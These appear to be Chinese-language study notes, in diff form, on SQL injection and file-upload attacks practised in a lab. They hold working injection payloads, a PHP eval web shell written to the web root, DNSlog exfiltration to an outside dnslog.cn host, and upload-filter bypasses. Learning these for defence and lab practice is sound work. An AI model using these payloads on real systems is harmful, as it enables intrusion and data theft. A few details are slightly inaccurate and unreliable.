+<th>rand()</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>0.4336564638034035</td>
+</tr>
+<tr>
+<td>0.3362578994932192</td>
+</tr>
+<tr>
+<td>0.38032013678953064</td>
+</tr>
+<tr>
+<td>...</td>
+</tr>
+</tbody>
+</table>
+<p>大概就是这种效果</p>
+<pre><code class="language-sql">select floor(rand(0),*2) from users;
+</code></pre>
+<p>如果是这种，那么它就算的结果是<strong>==固定的==</strong>，按照<strong>==一定顺序==</strong>排列</p>
+<h5>floor()函数</h5>
+<p><strong>向下取整</strong>    例如floor(rand())的结果就是0</p>
+<h5>seiling()函数</h5>
+<p><strong>向上取整</strong></p>
+<h5>concat_ws()函数</h5>
+<p>将括号内的数据用<strong>第一个字段连接</strong>起来</p>
+<pre><code class="language-sql">concat('-',database(),floor(rand()));
+</code></pre>
+<p>结果就是sceurity-0</p>
+<h5>as</h5>
+<p>起别名</p>
+<h5>count()函数</h5>
+<p>统计数量</p>
+<h4>例子</h4>
+<pre><code class="language-sql">select count(*),concat_ws('-',(database()),floor(rand()*2)) as a from users group by a;
+</code></pre>
+<p>这种<strong>偶尔</strong>会出现<strong>报错</strong>，但会把<strong>==database()的结果==</strong>显示出来</p>
+<p>用**==rand(0)<em>2==</em>*一定会报错</p>
+<pre><code class="language-sql">http://192.168.14.129/sql/Less-5/?id=-1' union select 1,count(*),concat_ws('-',(select version()),floor(rand(0)*2) ) as a from information_schema.tables group by a --+
+</code></pre>
+<p>用floor报错查询<strong>数据库版本</strong></p>
+<pre><code class="language-sql">http://192.168.14.129/sql/Less-5/?id=-1' union select 1,count(*),concat_ws('-',(select concat('~',username,':',password) from users limit 0,1),floor(rand(0)*2) ) as a from information_schema.tables group by a --+
+</code></pre>
+<p>group_concat 函数不能用，可以尝试<strong>concat_ws</strong>，配合<strong>limit</strong></p>
+<h4>自连接报错链（无information_schema时的报错注入）</h4>
+<p>当 <code>information_schema</code> 被<strong>==禁用或过滤==</strong>时，可以用<strong>==自连接报错==</strong>（self-join error chain）来<strong>==同时获取表名和列数据==</strong>，无需依赖系统表。</p>
+<p><strong>核心原理</strong>：
+利用 <code>JOIN</code> 将查询结果与自身做<strong>笛卡尔积</strong>，配合 <code>GROUP BY</code> + <code>COUNT</code> 触发<strong>==重复键（Duplicate entry）报错==</strong>，将目标数据拼接进报错信息中输出。</p>
+<h5>自连接获取表名</h5>
+<pre><code class="language-sql">?id=-1' union select 1,2,count(*),concat_ws('~',(select group_concat(table_name) from mysql.innodb_table_stats where database_name=database()),floor(rand(0)*2)) as a from mysql.innodb_table_stats as t1 join mysql.innodb_table_stats as t2 group by a--+
+</code></pre>
+<p><strong>拆解说明</strong>：</p>
+<p><code>FROM mysql.innodb_table_stats AS t1 JOIN mysql.innodb_table_stats AS t2</code></p>
+<ul>
+<li>将 <code>mysql.innodb_table_stats</code> 与自己做<strong>内连接（JOIN）</strong>，产生大量重复行作为 <code>GROUP BY</code> 的基数。</li>
+<li>由于该表通常<strong>本身行数不多</strong>（只有几个库的统计），自连接可<strong>==指数级扩充临时表行数==</strong>，确保触发 <code>floor(rand()*2)</code> 的重复键错误。</li>
+</ul>
+<p><code>concat_ws('~', (...), floor(rand(0)*2))</code></p>
+<ul>
+<li>把<strong>要查询的数据</strong>与 <code>floor(rand(0)*2)</code> 拼在一起作为 <code>GROUP BY</code> 的 key。</li>
+<li><code>rand(0)*2</code> 固定序列为 <code>0,1,</code>==<code>0,</code>==<code>1,1,0,...</code>，第三个值开始会出现重复值碰撞，触发 <code>Duplicate entry</code> 报错，<strong>报错内容正好包含我们拼接的数据</strong>。</li>
+</ul>
+<h5>自连接获取列名</h5>
+<p>当 <code>mysql.innodb_table_stats</code> 可用时，进一步查列名：</p>
+<pre><code class="language-sql">?id=-1' union select 1,2,count(*),concat_ws('~',(select group_concat(column_name) from information_schema.columns where table_schema=database() and table_name='users'),floor(rand(0)*2)) as a from mysql.innodb_index_stats as t1 join mysql.innodb_index_stats as t2 group by a--+
+</code></pre>
+<h5>通用自连接公式（任意系统表）</h5>
+<p>只要有一个<strong>==可访问的多行系统表==</strong>，就能构造自连接报错。常用充当"行数放大器"的系统对象：</p>
+<p><strong>mysql数据库</strong>：
+| 系统表 / 视图 | 说明 |
+| ---- | ---- |
+| <code>mysql.innodb_table_stats</code> | InnoDB表统计，含所有库表名 |
+| <code>mysql.innodb_index_stats</code> | InnoDB索引统计，行的数量够大 |
+| <code>sys.schema_table_statistics_with_buffer</code> | sys库表统计视图 |
+| <code>sys.schema_auto_increment_columns</code> | 自增列信息视图 |
+| <code>information_schema.tables</code> | 若未被过滤，通常行数足够 |
+| <code>information_schema.columns</code> | 列信息，行数最大 |
+| <code>information_schema.processlist</code> | 当前进程列表 |
+| <code>mysql.db</code> | 数据库级权限表 |
+| <code>mysql.user</code> | 用户表 |</p>
+<p><strong>PostgreSQL</strong>：</p>
+<pre><code class="language-sql">SELECT count(*),concat('~',(SELECT current_database()),floor(random()*2)) as a FROM pg_class t1, pg_class t2 GROUP BY a
+</code></pre>
+<p><strong>MSSQL</strong>：</p>
+<pre><code class="language-sql">SELECT TOP 1 concat('~',db_name(),'~') + CONVERT(varchar,floor(rand()*2)) FROM sysobjects t1, sysobjects t2 GROUP BY concat('~',db_name(),'~') + CONVERT(varchar,floor(rand()*2)) HAVING count(*)&gt;1
+</code></pre>
+<p><strong>Oracle（11g及以上）</strong>：</p>
+<pre><code class="language-sql">SELECT * FROM (SELECT COUNT(*), (SELECT banner FROM v$version WHERE ROWNUM=1) || '~' || FLOOR(DBMS_RANDOM.VALUE(0,2)) a FROM all_tables t1, all_tables t2 GROUP BY (SELECT banner FROM v$version WHERE ROWNUM=1) || '~' || FLOOR(DBMS_RANDOM.VALUE(0,2))) WHERE ROWNUM=1
+</code></pre>
+<h5>Key 重复冲突触发条件</h5>
+<p><code>floor(rand(0)*2)</code> 的<strong>固定序列</strong>是成功的关键：</p>
+<table>
+<thead>
+<tr>
+<th>执行顺序</th>
+<th><code>rand(0)*2</code></th>
+<th><code>floor()</code></th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>第1次</td>
+<td>0.3104...</td>
+<td>0</td>
+</tr>
+<tr>
+<td>第2次</td>
+<td>0.6211...</td>
+<td>0</td>
+</tr>
+<tr>
+<td>第3次</td>
+<td>0.1552...</td>
+<td>0</td>
+</tr>
+<tr>
+<td>第4次</td>
+<td>0.4657...</td>
+<td>0</td>
+</tr>
+</tbody>
+</table>
+<blockquote>
+<p><code>rand(0)</code> 的序列是<strong>==伪随机但固定的==</strong>。
+当 <code>GROUP BY</code> 计算 key 时，<code>floor(rand(0)*2)</code> 在<strong>==第3次==</strong>调用时会产生与之前不同的值，而 MySQL 尝试插入时检测到<strong>重复的 key</strong>，触发 <code>Duplicate entry</code> 错误。</p>
+<p><strong>==没有 rand(0)==</strong>（即 <code>rand()</code> 不带种子）则会生成真正随机序列，可能<strong>不会报错</strong>，因为每次调用结果不同，不会触发重复键冲突。</p>
+</blockquote>
+<h5>不使用 floor / rand 的替代方案</h5>
+<pre><code class="language-sql">-- name_const 方式（某些版本可用）
+?id=1' union select 1,2,count(*),concat_ws('~',(select database()),name_const('x',1)) as a from information_schema.tables t1, information_schema.tables t2 group by a--+
+
+-- 直接使用重复列值
+?id=1' union select 1,2,count(*),concat_ws('~',(select database()),repeat('a',1)) as a from information_schema.columns t1, information_schema.columns t2 group by a--+
+</code></pre>
+<h5>ExtractValue + 自连接变体（无 UNION）</h5>
+<p>若 <code>UNION</code> 不可用，可用 <strong>AND</strong> 将自连接逻辑嵌入 <code>extractvalue</code> 的子查询中：</p>
+<pre><code class="language-sql">?id=1' and extractvalue(1,concat(0x7e,(select concat_ws('~', database(), floor(rand(0)*2)) as a from mysql.innodb_table_stats t1, mysql.innodb_table_stats t2 group by a)))--+
+</code></pre>
+<blockquote>
+<p>此方法不依赖 UNION，仅靠 <code>AND</code> + <code>extractvalue</code> 就把数据从<strong>报错信息</strong>中带出。</p>
+</blockquote>
+<h5>self-join 双查询报错（经典 double-query error）</h5>
+<p>另一种变体：直接通过 <strong>double-query</strong> 结构用子查询驱动报错，常用于无法 UNION 且无法使用系统表做自连接的场景：</p>
+<pre><code class="language-sql">?id=1' and (select 1 from (select count(*),concat_ws('~',(select database()),floor(rand(0)*2)) as a from information_schema.tables group by a) b)--+
+</code></pre>
+<p><strong>拆解</strong>：
+- 内层 <code>SELECT count(*), concat_ws('~', ...) FROM information_schema.tables GROUP BY a</code> 触发 floor 报错
+- 外层 <code>SELECT 1 FROM (xxx) b</code> 只是包装器，让报错信息正常输出
+- 整体用 <code>AND (SELECT 1 FROM (...))</code> 代替 <code>UNION SELECT</code>，适合<strong>==无回显位但有报错==</strong>的场景</p>
+<h4>盲注</h4>
+<p>页面<strong>没有报错</strong>，也<strong>没有回显</strong>，不知道数据库具体返回值的情况下，对数据库的内容进行<strong>猜解</strong>，实行sql注入。</p>
+<h5>盲注分类</h5>
+<p>布尔盲注，时间盲注，报错盲注</p>
+<h5>布尔盲注</h5>
+<p>web页面只返回<strong>ture真</strong>，<strong>false假</strong>两种类型。利用页面返回不同，逐个猜解数据。</p>
+<h6>ascii()</h6>
+<p>显示字母的ascii码</p>
+<pre><code class="language-sql">select ascii('e');
+</code></pre>
+<p>结果就是101</p>
+<h6>substr()</h6>
+<p>和substr类似</p>
+<pre><code class="language-sql">substr('abcd',1,1);
+</code></pre>
+<p>结果是<strong>a</strong></p>
+<h6>例子</h6>
+<pre><code class="language-sql">http://192.168.14.129/sql/Less-8/?id=2' and ascii(substr((select database()),1,1)) &gt;= 110 --+
+</code></pre>
+<p>可以用这种方法来判断<strong>数据库的名称</strong></p>
+<pre><code class="language-sql">select substr((select table_name from information_schema.tables where table_schema=database() limit 0,1) 1,1)&gt;=100--+
+</code></pre>
+<p>用这种方法查<strong>表名</strong></p>
+<h5>时间盲注</h5>
+<p>web页面<strong>只返回一个正常页面</strong>。利用页面<strong>==响应时间==</strong>不同，逐个拆解数据。</p>
+<p><strong>sleep()函数</strong></p>
+<p>休眠多少秒</p>
+<p><strong>if()函数</strong></p>
+<pre><code class="language-sql">select if(1=1,sleep(0),sleep(3));
+</code></pre>
+<p>1=1为真，执行<strong>sleep(0)</strong>。</p>
+<p>例子</p>
+<pre><code class="language-sql">http://192.168.14.129/sql/Less-9/?id=1' and if((ascii(substr((select database()),1,1))&gt;115),sleep(0),sleep(3))--+
+</code></pre>
+<p>把if语句<strong>第一个参数</strong>换成要查询的命令即可</p>
+<h4>sql注入 文件上传</h4>
+<pre><code class="language-sql">SHOW VARIABLES LIKE '%secure%';
+</code></pre>
+<p>用来查看mysql是否有<strong>读写文件的权限</strong></p>
+<p>看<strong>secure_file_priv</strong>的值为空说明有<strong>所有文件</strong>的读写权限</p>
+<h5>一句话木马</h5>
+<pre><code class="language-php">&lt;?php @eval($_POST[password]);?&gt;
+</code></pre>
+<h5>例子</h5>
+<pre><code class="language-sql">http://192.168.14.129/sql/Less-7/?id=-2')) union select 1,2,&quot;&lt;?php @eval($_POST['haha']);?&gt;&quot; into outfile &quot;C://phpstudy_pro//WWW//haha.php&quot; --+
+</code></pre>
+<p>把<strong>一句话木马</strong>写入网站的目录</p>
+<p><img alt="image-20260131174018110" src="D:\TyporaNote\Web安全\image-20260131174018110.png" /></p>
+<p>再用<strong>蚁剑连接</strong></p>
+<h4>DNSlog手动注入</h4>
+<h5>load_file()</h5>
+<pre><code class="language-sql">select load_file(&quot;C:\\benben.txt&quot;)
+</code></pre>
+<h5>UNC</h5>
+<p><strong>UNC路径</strong>（Universal Naming Convention，通用命名约定）是 Windows 系统中用于访问网络共享资源的标准化格式。</p>
+<p>格式:    <code>\\计算机名\共享名\路径\文件</code></p>
+<p>计算机名可以是<strong>域名</strong>和<strong>IP地址</strong></p>
+<h5>用到的网站</h5>
+<pre><code class="language-http">http://www.ceye.io
+http://www.dnslog.cn
+</code></pre>
+<h5>例子</h5>
+<pre><code class="language-sql">http://192.168.14.129/sql/Less-9/?id=1' and (select load_file(concat(&quot;//&quot;,(select database()),&quot;.qxdv6w.dnslog.cn/benben.txt&quot;))) --+
+</code></pre>
+<p>查看数据库名</p>
+<pre><code class="language-sql">http://192.168.14.129/sql/Less-9/?id=1' and (select load_file(concat(&quot;//&quot;,(select table_name from information_schema.tables where table_schema=database() limit 0,1),&quot;.eppjca.dnslog.cn/benben.txt&quot;))) --+
+</code></pre>
+<p>查看表名</p>
+<p>(select load_file(concat("//",(select database()),".eppjca.dnslog.cn/benben.txt"))) --+</p>
+<h4>POST union注入</h4>
+<h5>post提交和get提交</h5>
+<ol>
+<li>get提交可以被<strong>缓存</strong>，post提交不会</li>
+<li>get提交参数会保存在浏览器的<strong>历史记录</strong>里，post提交不会</li>
+<li>get提交可以被<strong>收藏为书签</strong>，post提交不会</li>
+<li>get提交有<strong>==长度限制==</strong>，最长有<strong>2048个字符</strong>。post提交没有要求，不是只允许使用ASCII字符，还可以使用二进制数据。</li>
+</ol>
+<p><strong>post提交</strong>比get提交<strong>==安全==</strong></p>
+<h5>万能密钥</h5>
+<p>admin' <strong>==or 1=1 #==</strong></p>
+<p><img alt="image-20260209160242580" src="D:\TyporaNote\Web安全\image-20260209160242580.png" /></p>
+<p>username存在<strong>注入点</strong>，用<strong>or</strong>指令绕过密码验证</p>
+<h5>例子</h5>
+<pre><code class="language-sql">uname=' union select 1,(database()) #&amp;passwd=admin&amp;submit=Submit
+</code></pre>
+<p><img alt="image-20260209160655512" src="D:\TyporaNote\Web安全\image-20260209160655512.png" /></p>
+<p>把注入写入<strong>请求体</strong>里，其他不变</p>
+<h4>POST 报错注入</h4>
+<pre><code class="language-sql">passwd=admin') union select count(*),concat_ws('-',(select database()),floor(rand(0)*2)) as a from information_schema.tables  group by a #&amp;submit=Submit&amp;uname=admin
+</code></pre>
+<p>把内容写入请求体的<strong>floor报错</strong></p>
+<pre><code class="language-sql">passwd=admin') union select count(*),concat_ws('-',(select concat(username,':',password) from users  limit 1,1),floor(rand(0)*2)) as a from information_schema.tables  group by a#&amp;submit=Submit&amp;uname=admin
+</code></pre>
+<p>查看<strong>用户名和密码</strong></p>
+<h4>POST布尔注入</h4>
+<pre><code class="language-sql">passwd=admin&amp;submit=Submit&amp;uname=adm' or ascii(substring((select database()),1,1))&gt;=115#
+</code></pre>
+<h4>POST时间盲注</h4>
+<pre><code class="language-sql">passwd=admin&amp;submit=Submit&amp;uname=adm' or if((ascii(substring((select database()),1,1))&gt;=115),sleep(0),sleep(2))#
+</code></pre>
+<h4>POST DNSlog注入</h4>
+<pre><code class="language-sql">passwd=admin&amp;submit=Submit&amp;uname=adm' and (load_file(concat(&quot;//&quot;,(select database()),)))#
+</code></pre>
+<h4>HTTP头uagent注入</h4>
+<p>User-Agent（UA）</p>
+<ul>
+<li><strong>作用</strong>：标识客户端浏览器、操作系统</li>
+<li><strong>注入点</strong>：如果后端把 UA 写入数据库，且没有过滤</li>
+</ul>
+<p>代码审计发现对uagent有写入数据表操作，且没有<strong>检查</strong>，考虑uagent注入。</p>
+<pre><code class="language-php">$insert=&quot;INSERT INTO `security`.`uagents` (`uagent`, `ip_address`, `username`) VALUES ('$uagent', '$IP', $uname)&quot;;
+</code></pre>
+<p>然后uagent注入就行了</p>
+<pre><code>User-Agent: ' or updatexml(1,concat('~',(select database())),3),2,3) #
+</code></pre>
+<p><img alt="" src="D:\TyporaNote\Web安全\image-20260224104531410.png" /></p>
+<h4>HTTP头referer</h4>
+<pre><code>Referer: ' or extractvalue(1,concat('~',(select group_concat(column_name) from information_schema.columns where table_schema=database() and table_name='users'))),2)#
+</code></pre>
+<p><img alt="image-20260224145644882" src="D:\TyporaNote\Web安全\image-20260224145644882.png" /></p>
+<h4>HTTP头cookie</h4>
+<p>和上面两个同理</p>
+<pre><code>Cookie: uname=' union select 1,2,(select group_concat(username,':',password) from users ) #
+</code></pre>
+<p><img alt="image-20260224153059547" src="D:\TyporaNote\Web安全\image-20260224153059547.png" /></p>
+<h4>过滤注释符绕过</h4>
+<p>由这张图可以推出原始的sql语句是SELECT * FROM users WHERE id='1' LIMIT 0,1</p>
+<p>所以正常情况下是输入1，而我输入了1',使其语句变成SELECT * FROM users WHERE id='1'' LIMIT 0,1使得报错</p>
+<p><img alt="image-20260524151837155" src="C:\Users\ASUS\AppData\Roaming\Typora\typora-user-images\image-20260524151837155.png" /></p>
+<p>这个靶场里面过滤--和#，使其无法用注释符，那就换种方法，先确认闭合方式为'。</p>
+<p>图中可以判断出后端的sql语句为SELECT ... FROM ... WHERE id='$id' LIMIT 0,1</p>
+<p>然后我们输入的1' order by 3#,因为注释符被过滤，然后我们输入的在后端的sql语句就变成</p>
+<p>SELECT ... FROM ... WHERE id='1' order by 3' LIMIT 0,1 然后报错</p>
+<p><img alt="image-20260524152305935" src="C:\Users\ASUS\AppData\Roaming\Typora\typora-user-images\image-20260524152305935.png" /></p>
+<p>已经确认了闭合方式为'，可以输入1' order by 3 or '1' and '1绕过</p>
+<p>这时后端的sql语句为SELECT ... FROM ... WHERE id='1' order by 3 or '1' and '1' LIMIT 0,1这个，就不会报错</p>
+<p>然后查看回显位用union联合注入获得数据，或者尝试其他注入方式获得数据</p>
+<p><img alt="image-20260524152908572" src="C:\Users\ASUS\AppData\Roaming\Typora\typora-user-images\image-20260524152908572.png" /></p>
+<h4>被过滤的字符绕过方法</h4>
+<p><img alt="image-20260524153040504" src="C:\Users\ASUS\AppData\Roaming\Typora\typora-user-images\image-20260524153040504.png" /></p>
+<p>过滤了and和or，大小写绕过：anD，Or；双写绕过：anand,oorr；或者用&amp;&amp;代替and，用||代替or；</p>
+<h4>空格和逗号过滤的绕过方式</h4>
+<p><strong>空格过滤绕过的方法：</strong></p>
+<p><img alt="image-20260524153550838" src="C:\Users\ASUS\AppData\Roaming\Typora\typora-user-images\image-20260524153550838.png" /></p>
+<p>如果URL编码不可用，可以尝试报错注入，例如查库名extractvalue(1,concat('~',(database())))</p>
+<p>查表名extractvalue(1,concat('~',(select(group_concat(table_name))from(information_schema.tables)where(table_schema=database()))))</p>
+<p>查列名extractvalue(1,concat('~',(select(group_concat(column_name))from(information_schema.columns)where(table_schema=database())and(table_name='users'))))</p>
+<p>获得列数据(报错注入输出有字节限制，最多输出32字节的数据)</p>
+<p>extractvalue(1,concat('~',(select(substr(group_concat(username,password),1,32))from(users))))</p>
+<p>extractvalue(1,concat('~',(select(substr(group_concat(username,password),32,32))from(users))))</p>
+<p><strong>逗号过滤绕过方式：</strong></p>
+<h3><strong>宽字节注入</strong></h3>
+<p>为了防止SQL注入，程序会对用户输入中的特殊字符（如单引号 '）进行转义，在它前面加一个反斜杠，变成 \'</p>
+<p>当数据库的编码是GBK时，它会认为两个字节才构成一个完整的字符</p>
+<p>%df 和转义符 \（它的编码是 %5c）在GBK编码下被组合成了一个新的汉字（比如“運”）</p>
+<p>常见的用于攻击的字符：</p>
+<p>字符  GBK编码   效果
+%df 0xDF    与 (0x5C) 组合成"運"
+%bf 0xBF    与 (0x5C) 组合成"縗"
+%e5 0xE5    与 (0x5C) 组合成"迵"
+%fe 0xFE    与 (0x5C) 组合成"ˉ"
+%c1 0xC1    与 (0x5C) 组合成"Ⅵ"</p>
+<pre><code class="language-sql">联合查询
+?id=%df' UNION SELECT 1,2,3 -- 
+报错注入
+?id=%df' AND extractvalue(1,concat(0x7e,database())) -- 
+</code></pre>
+<h3>文件上传</h3>
+<h4>前端验证</h4>
+<p><strong>禁用JavaScript</strong>，或<strong>抓包修改</strong>文件名即可</p>
+<h4>MIME绕过</h4>
+<p>MIME</p>
+<p><code>Content-Type</code> 是 HTTP 协议中的一个头字段，用于指示发送给接收方的数据的媒体类型（也称为<strong>MIME类型</strong>）</p>
+<pre><code>常见 MIME 类型             含义
+text/plain          纯文本（普通文字）
+text/html           HTML网页
+text/css            CSS样式表
+text/javascript     JavaScript代码
+image/png           PNG图片
+image/jpeg          JPEG图片
+application/json    JSON数据
+application/xml     XML数据
+application/php     PHP代码
+</code></pre>
+<p><code>Content-Type</code> 是 <strong>==字段名==</strong>，MIME 类型是 <strong>==字段值==</strong></p>
+<h4>httpd-config</h4>
+<p>作用：包含 Apache HTTP 服务器的全局行为和默认设置</p>
+<p>作用范围：整个服务器</p>
+<p>优先级：较低</p>
+<p>生效方式：管理员权限，重启服务器后生效</p>
+<h4>.htaccess</h4>
+<p>作用：分布式配置文件，一般用于 URL 重写、认证、访问控制等</p>
+<p>作用范围：特定目录（一般是网站根目录）及其子目录</p>
+<p>优先级：较高，可覆盖 Apache 的主要配置文件(httpd-config)</p>
+<p>生效方式：修改后立刻生效</p>
+<p>htaccess文件是Apache服务器中的一个配置文件，它负责相关目录下的<strong>==网页配置==</strong>。通过htaccess文件，可以帮我们实现：网页301重定向、自定义404错误页面、<strong>==改变文件扩展名==</strong>、允许/阻止特定的用户或者目录的访问、禁止目录列表、<strong>配置默认文档</strong>等功能</p>
+<p>简单来说，就是我上传了一个.htaccess文件到服务器，那么服务器之后就会将特定格式的文件以<strong>php格式解析</strong>。</p>
+<p>文件名就是.htaccess</p>
+<pre><code>AddType application/x-httpd-php .png  //.png文件当作php文件解析
+SetHandler application/x-httpd-php    //把当前目录所有文件都强制当PHP文件执行
+</code></pre>
+<p>这时再上传.png的文件就可以了</p>
+<pre><code>&lt;FilesMatch &quot;1&quot;&gt;
+　　SetHandler application/x-httpd-php
+　　&lt;/FilesMatch&gt;
+</code></pre>
+<p>可以在.htaccess 加入php解析规则</p>
+<p>类似于把<strong>文件名包含1的解析成php</strong></p>
+<p>1.png 就会以<strong>php执行</strong></p>
+<h4>php.ini</h4>
+<p>作用：存储了对整个 PHP 环境生效的配置选项。它通常位于 PHP 安装目录中</p>
+<p>作用范围：所有运行在该 PHP 环境中的 PHP 请求</p>
+<p>优先级：较低</p>
+<p>生效方式：重启php或web服务器</p>
+<h4>. user.ini</h4>
+<p>作用: 特定于用户或特定目录的配置文件, 通常位于 Web 应用程序的根目录下。</p>
+<p>它用于覆盖或追加全局配置文件（如 php.ini）中的 PHP 配置选项。</p>
+<p>作用范围: 存放该文件的目录以及其子目录</p>
+<p>优先级: 较高，可以覆盖 php.ini</p>
+<p>生效方式: 立即生效</p>
+<p>配置项                           作用                                                             利用方式</p>
+<p>auto_prepend_file     在 PHP 文件执行前自动包含一个文件    包含图片马 / 日志文件
+auto_append_file       在 PHP 文件执行后自动包含一个文件    同上
+include_path               修改包含路径                                             配合其他技术使用</p>
+<p>典型一句话利用（写进.user.ini）:</p>
+<p>auto_pretend_file=shell.jpg（图片马）</p>
+<p>效果：
+同目录下任意 <code>.php</code> 文件执行前，都会自动包含 <code>shell.jpg</code> 中的 PHP 代码 → <strong>获得 shell</strong></p>
+<h4>大小写绕过</h4>
+<p>原理：</p>
+<ol>
+<li><strong>服务器检查</strong>：当文件上传时，服务器程序（如PHP）会检查它的后缀名（例如 <code>.php</code>）。如果代码没有统一转换为小写，它可能会认为 <code>.Php</code> 或 <code>.pHp</code> 是合法的，从而放行。</li>
+<li><strong>操作系统解析</strong>：文件最终存储在服务器上。如果服务器是 <strong>Windows 系统</strong>，它对文件名大小写不敏感，因此 <code>.Php</code> 文件会被当作 <code>.php</code> 文件正常解析和执行。</li>
+</ol>
+<h4>点绕过</h4>
+<p>原理：</p>
+<ol>
+<li><strong>后端代码的"刻板"匹配</strong>：许多后端验证代码会简单地查找文件名中最后一个点(<code>.</code>)后的内容作为文件后缀。对于像<code>shell.php.</code>这样的文件名，它会认为后缀是<code>php.</code>（包含了一个点）。如果开发者将<code>.php</code>列入黑名单，<code>php.</code>恰好不在其中，因此后端会错误地放行。</li>
+<li><strong>Windows的"自动纠错"机制</strong>：文件最终需要存储在服务器的文件系统中。当在Windows系统上创建一个以点(<code>.</code>)结尾的文件（如<code>shell.php.</code>）时，系统会自动“修剪”掉末尾的点，将其保存为<code>shell.php</code>。这样，一个原本不具威胁的文件名最终被还原成了可执行的WebShell。</li>
+<li>若源代码没有使用deldot()过滤文件名末尾的点，可以使用文件名后加 .进行绕过，即1.php.</li>
+</ol>
+<p><strong>空格绕过</strong>和点绕过原理相似，Windows的文件系统保存时会自动把<strong>==最后一个空格删掉==</strong></p>
+<p>使用 <code>deldot()</code> 删除文件名末尾的点</p>
+<blockquote>
+<p>deldot() 函数从末尾向前检测，检测到第一个点后，会继续向前检测，但遇到空格会停下来</p>
+<p>上传 shell.php，抓包修改后缀为 shell.php. .（点 + 空格 + 点），利用过程如下：
+黑名单过滤阶段：
+服务器先提取文件扩展名，strrchr() 会取最后一个 . 后的内容，也就是空字符（或空格），因此不会匹配到黑名单里的 .php，成功绕过检测。
+deldot() 处理阶段：
+函数从末尾向前扫描，遇到最后一个 . 开始删除，往前遇到空格就停止，所以文件名会变成 shell.php. （末尾带空格）。
+Windows 系统自动处理：
+Windows 系统会自动忽略文件名末尾的点和空格，最终文件实际被保存为 shell.php，可以被解析执行</p>
+</blockquote>
+<h4>空格绕过</h4>
+<p><code>trim()</code> 是<strong>字符串处理函数</strong>，作用是：<strong>去掉字符串</strong> <strong>开头和结尾的空白字符</strong>（空格、换行、制表符等），<strong>中间的空格保留不动</strong>，由于 trim() 函数的作用是去除字符串两端的空格，若没有该tirm()函数，攻击者可在文件后缀名中插入空格。只要该文件名不在黑名单内，就能绕过检测并成功上传。</p>
+<p>Windows 系统在处理文件名时，会自动忽略末尾的空格。</p>
+<h4>补充</h4>
+<pre><code class="language-php">&lt;script language=&quot;php&quot;&gt;@eval($_POST['pwd']);&lt;/script&gt;
+</code></pre>
+<p>script虽然通常表示<strong>JavaScript</strong>,但通过<strong>language="php"</strong>，在<strong>==php解释器里也能被执行==</strong>。</p>
+<h4>::$DATA 绕过（Windows NTFS）</h4>
+<p>源代码中缺少$file_ext = str_ireplace('::$DATA', '', $file_ext);//去除字符串::$DATA，</p>
+<p>php在window的时候如果文件名+"::$DATA"会把::$DATA之后的数据当成文件流处理,不会检测后缀名，且保持"::$DATA"之前的文件名 他的目的就是不检查后缀名。</p>
+<h4>文件头检查</h4>
+<p><strong>文件头</strong>（File Header，也称文件签名或魔数）是文件开头的若干字节，用于标识文件的实际类型，而不是依赖文件扩展名。</p>
+<p><strong>绕过方法</strong>：攻击者可以在恶意文件开头插入合法的文件头（例如 <code>FF D8 FF</code>），让检测工具误认为是图片，同时后面拼接 PHP 代码。这种技巧称为<strong>图片马</strong>或<strong>文件头伪造</strong>。</p>
+<p>gif的文件头为<strong>GIF89a</strong></p>
+<p>一些情况下使用jpg的<strong>MIM</strong>E，也可以用GIF的<strong>文件头</strong>，因为有<strong>==可读的ASCII串==</strong>，实现起来也比较方便</p>
+<h4>字节标识绕过</h4>
+<p><img alt="image-20260521200858884" src="C:\Users\ASUS\AppData\Roaming\Typora\typora-user-images\image-20260521200858884.png" /></p>
+<p>在恶意文件（如 PHP 木马）的开头，加上正常图片的魔术数字，让服务器误以为是图片。</p>
+<p>在010中去修改，在前两个修改，图中修改头两个字节为png</p>
+<p><img alt="image-20260521202018615" src="C:\Users\ASUS\AppData\Roaming\Typora\typora-user-images\image-20260521202018615.png" /></p>
+<p>图片马加文件包含，先判断需要上传文件的类型，然后新建一个1.php，里面写入一句话木马，然后拖进010修改上传文件的前两个字节，进而让服务器误以为是图片实现绕过，但是蚁剑连接不上，不会以php的形式解析，而是根据改后的文件类进行解析。</p>
+<p><img alt="image-20260521203321009" src="C:\Users\ASUS\AppData\Roaming\Typora\typora-user-images\image-20260521203321009.png" /></p>
+<p>可以看出这个include通过是通过get的形式，用URL参数?file=接收一个文件名，然后用include语句去包含并执行这个文件。?file=这个地方写刚才上传图片马的位置，然后再用蚁剑测试是否可以连通。</p>
+<h4>getimagesize()</h4>
+<p>getimagesize()会检查图片<strong>开头的魔数</strong>和<strong>图片的结构</strong>（尺寸，类型），因此最好在一个<strong>完整的图片</strong>后插入php代码。</p>
+<p>第一行 <code>GIF89a</code> 是合法的 GIF 文件头，<code>getimagesize()</code> 会识别为图片，直接通过上传校验。</p>
+<p>第二行是你的 PHP 一句话木马，和图片头用换行分隔，无多余数据。</p>
+<p>然后修改文件后缀（根据靶场要求），然后上传。</p>
+<p><img alt="image-20260521213816261" src="C:\Users\ASUS\AppData\Roaming\Typora\typora-user-images\image-20260521213816261.png" /></p>
+<p>发现能够上传，接着用文件包含漏洞让其内部php文件能够被执行</p>
+<p>?file=这里写的是刚刚上传文件的路径</p>
+<p><img alt="image-20260521213935739" src="C:\Users\ASUS\AppData\Roaming\Typora\typora-user-images\image-20260521213935739.png" /></p>
+<p><code>PNG 文件头：89 50 4E 47 0D 0A 1A 0A</code></p>
+<p><code>JPG 文件头：FF D8 FF E0</code></p>
+<p>仅仅插入<strong>文件头不可行</strong></p>
+<p>但是下面的exif_imagetype()就可以</p>
+<h4>exif_imagetype()</h4>
+<p>exif_imagetype() 是和 getimagesize() 类似的图片校验函数，不过它只读取文件开头的几个字节来判断文件类型，效率更高，也是上传场景里的常见拦截点。</p>
+<p>exif_imagetype()通过读取<strong>==文件头签名==</strong>，来获取<strong>==图片类型==</strong>。</p>
+<h4>二次渲染绕过</h4>
+<h4>00截断</h4>
+<p><strong>0x00 ， %00 ， /00</strong> 之类的截断，都是一样的，只是不同表示而已。</p>
+<p>在url中 %00 表示ascll码中的 0 ，而ascii中0作为特殊字符保留，表示字符串结束，所以当url中出现%00时就会认为<strong>==读取已结束==</strong>。</p>
+<pre><code>https://xxx.com/upload/?filename=test.txt    此时输出是test.txt
+</code></pre>
+<pre><code>https://xxx.com/upload/?filename=test.php%00.txt    此时输出的是test.php
+</code></pre>
